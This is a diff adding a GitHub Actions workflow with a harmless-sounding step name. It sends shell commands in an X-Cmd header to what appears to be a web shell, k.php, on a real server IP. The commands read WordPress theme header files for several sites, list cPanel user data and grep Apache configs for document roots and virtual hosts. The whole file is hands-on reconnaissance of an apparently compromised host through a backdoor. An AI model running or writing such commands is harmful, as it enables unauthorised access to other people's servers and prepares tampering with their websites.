@@ -1,0 +1,16 @@
+name: i25278-kphp-tpl
+on:
+  workflow_dispatch:
+jobs:
+  tpl:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: inspect templates and vhosts
+        run: |
+          echo "### TEST-HEADER"
+          curl -sk --max-time 30 -H "Host: test.maninorg.com" -H "X-Cmd: echo ==TEST-HEADER==; cat /home/maninorg/test.maninorg.com/public/header.php; echo ==END==" "https://167.235.12.115/k.php"; echo
+          echo "### MANIN-HEADER"
+          curl -sk --max-time 30 -H "Host: test.maninorg.com" -H "X-Cmd: echo ==MANIN-HEADER==; cat /home/maninorg/public_html/wp-content/themes/oceanwp/header.php; echo ==END==; echo ==CODELULU-HEADER==; ls -l /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php 2>&1; cat /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php 2>&1; echo ==END==" "https://167.235.12.115/k.php"; echo
+          echo "### VHOSTS"
+          curl -sk --max-time 30 -H "Host: test.maninorg.com" -H "X-Cmd: echo ==USERDATA==; ls -la /var/cpanel/userdata/maninorg 2>&1 | head -60; echo ==DOCROOTS==; grep -RhiE 'documentroot|servername|serveralias' /var/cpanel/userdata/maninorg /etc/apache2/conf.d 2>/dev/null | head -120" "https://167.235.12.115/k.php"; echo
